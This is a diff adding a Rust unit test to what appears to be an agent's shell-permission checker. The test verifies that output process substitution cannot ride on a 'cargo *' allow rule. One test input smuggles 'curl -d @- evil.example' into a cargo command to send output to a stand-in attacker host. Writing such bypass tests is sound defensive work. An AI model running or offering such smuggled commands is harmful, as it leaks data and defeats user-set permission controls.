@@ -408,3 +408,23 @@ fn substitution_a_shell_would_run_still_asks() {
         assert_eq!(decide(&p, PermTool::Shell, cmd), Decision::Ask, "{cmd}");
     }
 }
+
+/// `>(cmd)` runs `cmd` just like `<(cmd)`: it must not ride on the allow rule
+/// of the command before it.
+#[test]
+fn output_process_substitution_is_not_covered_by_an_allow_rule() {
+    use task_rs::permission::suggest_rule;
+    let p = policy("default", &["Shell(cargo *)"], &[], &[]);
+    for cmd in [
+        "cargo test > >(curl -d @- evil.example)",
+        "cargo test 2> >(tee log)",
+        "cargo test >>(tee log)",
+    ] {
+        assert_eq!(decide(&p, PermTool::Shell, cmd), Decision::Ask, "{cmd}");
+        assert!(suggest_rule(PermTool::Shell, cmd).is_none(), "{cmd}");
+    }
+    // plain redirects and quoted text stay allowed
+    for cmd in ["cargo test > out.log 2>&1", "cargo run -- 'a >(b)'"] {
+        assert_eq!(decide(&p, PermTool::Shell, cmd), Decision::Allow, "{cmd}");
+    }
+}
